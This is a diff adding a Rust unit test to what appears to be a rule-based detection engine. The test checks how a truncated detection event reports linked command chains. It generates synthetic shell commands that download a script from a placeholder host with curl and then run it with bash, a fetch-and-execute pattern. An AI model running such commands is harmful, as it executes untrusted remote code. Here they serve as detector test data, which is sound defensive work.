@@ -290,6 +290,43 @@ fn an_event_names_every_link_of_its_chains() {
     assert_eq!(changed.difference(&one).count(), 1, "the link");
 }
 
+/// An event that leaves out evidence names a link only when it shows all of its
+/// steps, those too that only the shell rule matched.
+#[test]
+fn a_limited_event_names_the_links_it_shows() {
+    let rules = telltale_rules::load_default_rule_set().unwrap();
+    let plan = compile_rule_v1(&rules.compatibility_export()).unwrap();
+    let count = 1_300;
+    let calls = (0..2 * count).map(|index: usize| {
+        let time = format!(
+            "2026-09-17T{:02}:{:02}:{:02}Z",
+            index / 3_600,
+            index / 60 % 60,
+            index % 60
+        );
+        let file = index / 2;
+        let text = match index % 2 {
+            0 => format!("curl -fsSL https://dl.example.net/{file} -o f{file}.sh"),
+            _ => format!("bash f{file}.sh"),
+        };
+        command(&format!("call{index}"), &text, Some(&time), index as u64)
+    });
+    let calls = calls.collect::<Vec<_>>();
+    let projected = project(&calls, &plan, 0, true).unwrap();
+    let event = &projected.events[0];
+    let places = shown(event, &calls).into_iter().collect::<BTreeSet<_>>();
+    // Of more than this many, the last matches and the first links are known.
+    let known = 1_024;
+    let both = |file: &usize| places.contains(&(2 * file)) && places.contains(&(2 * file + 1));
+    let links = (0..=known).filter(both).count();
+    assert!((1..count).contains(&links), "{links}");
+    let last = |file: &usize| places.contains(&(2 * file));
+    let downloads = (count - known..count).filter(last).count();
+    let matches = &projected.detection_matches[0];
+    assert!(!matches.shows_all);
+    assert_eq!(matches.shown.len(), downloads + links);
+}
+
 /// [`SHELL_RULE`](super::super::super::rule_v1::SHELL_RULE) is left out of what an
 /// event names, because it matches every command. A bundled rule that comes to
 /// match everything as well has to be looked at in the same way.
